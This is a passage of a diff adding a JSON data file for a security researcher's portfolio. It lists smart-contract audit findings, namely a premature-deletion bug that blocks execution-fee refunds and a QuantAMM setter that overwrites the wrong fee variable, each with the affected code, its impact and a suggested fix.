+            "html": "<ul>\n<li>Users are unable to reclaim the excess execution fee when withdrawing.</li>\n<li>Execution fees meant to be refunded remain stuck inside the contract.</li>\n<li>This leads to direct user fund loss and damages trust in the protocol.</li>\n</ul>"
+          },
+          {
+            "label": "fix",
+            "html": "<ul>\n<li>Reorder the Sequence of the function call in the <code>_handleReturn()</code> function.</li>\n<li>Create a temporary variable to store the execution fee before deleting the mapping.</li>\n</ul>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "affected code",
+            "lang": "solidity",
+            "code": "function _handleReturn(uint256 withdrawn, bool positionClosed, bool refundFee) internal {\n    ...\n    emit Burned(depositId, depositInfo[depositId].recipient, depositInfo[depositId].shares, amount);\n    _burn(depositId);\n\n    if (refundFee) {\n        uint256 usedFee = callbackGasLimit * tx.gasprice;\n        if (depositInfo[depositId].executionFee > usedFee) { // This condition fails since depositInfo is deleted\n            try IGmxProxy(gmxProxy).refundExecutionFee(\n                depositInfo[counter].owner, \n                depositInfo[counter].executionFee - usedFee\n            ) {} catch {}\n        }\n    }\n    ...\n}\n\nfunction _burn(uint256 depositId) internal {\n    EnumerableSet.remove(userDeposits[depositInfo[depositId].owner], depositId);\n    totalShares = totalShares - depositInfo[depositId].shares;\n    delete depositInfo[depositId]; // Premature deletion causing the bug\n}"
+          }
+        ]
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "quantamm",
+    "platform": "CodeHawks",
+    "protocol": "QuantAMM",
+    "pill": "c-sky",
+    "rank": "90th / 110",
+    "scope": "Algorithmic liquidity provision and dynamic temporal invariant curves.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/QuantAMM",
+    "findings": [
+      {
+        "title": "Incorrect Change of State Variable",
+        "summary": "<p>In the <code>UpdateWeightRunner</code> contract, two different types of protocol fees exist: one for swapping and one for withdrawal. However, the <code>setQuantAMMUpliftFeeTake()</code> function mistakenly modifies the <strong>swapping</strong> fee variable, which is incorrect.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The state variable <code>quantAMMSwapFeeTake</code> is being modified in <strong>both</strong>:</p>\n<ul>\n<li><code>setQuantAMMSwapFeeTake()</code> — (intended)</li>\n<li><code>setQuantAMMUpliftFeeTake()</code> — (unintended)</li>\n</ul>\n<p>This creates a conflict because <code>setQuantAMMUpliftFeeTake()</code> should be updating a separate variable named <code>quantAMMUpliftFeeTake</code>. But instead, it's overwriting <code>quantAMMSwapFeeTake</code>, affecting swap fee logic incorrectly.</p>"
+          },
+          {
+            "label": "impact",
+            "html": "<ul>\n<li>Incorrect state management may result in:</li>\n<li>Misconfigured fees for either swap or withdrawal,</li>\n<li>Unintended economic behavior,</li>\n<li>Potential financial loss to users or protocol due to incorrect fee accounting.</li>\n</ul>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "affected code",
+            "lang": "solidity",
+            "code": "function setQuantAMMUpliftFeeTake(uint256 _quantAMMUpliftFeeTake) external {\n    require(msg.sender == quantammAdmin, \"ONLYADMIN\");\n    require(_quantAMMUpliftFeeTake <= 1e18, \"Uplift fee must be less than 100%\");\n    uint256 oldSwapFee = quantAMMSwapFeeTake;\n    quantAMMSwapFeeTake = _quantAMMUpliftFeeTake; //  Bug: modifies wrong variable\n    emit UpliftFeeTakeSet(oldSwapFee, _quantAMMUpliftFeeTake);\n}\n\nfunction getQuantAMMUpliftFeeTake() external view returns (uint256) {\n    return quantAMMSwapFeeTake; //  Bug: returns wrong variable\n}"
+          },
+          {
+            "label": "suggested fix",
+            "lang": "solidity",
+            "code": "uint256 public quantAMMUpliftFeeTake = 0.5e18;\n\nfunction setQuantAMMUpliftFeeTake(uint256 _quantAMMUpliftFeeTake) external {\n    require(msg.sender == quantammAdmin, \"ONLYADMIN\");\n    require(_quantAMMUpliftFeeTake <= 1e18, \"Uplift fee must be less than 100%\");\n    uint256 oldUpliftFee = quantAMMUpliftFeeTake;\n    quantAMMUpliftFeeTake = _quantAMMUpliftFeeTake; //  Fix: use correct variable\n    emit UpliftFeeTakeSet(oldUpliftFee, _quantAMMUpliftFeeTake);\n}\n\nfunction getQuantAMMUpliftFeeTake() external view returns (uint256) {\n    return quantAMMUpliftFeeTake;\n}"
+          }
+        ]
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "private-review",
+    "platform": "NDA",
+    "protocol": "Private review",
+    "pill": "c-plum",
+    "rank": "2 engagements",
+    "scope": "",
+    "writeup_url": "",
+    "findings": [],
+    "private": true
+  }
+]
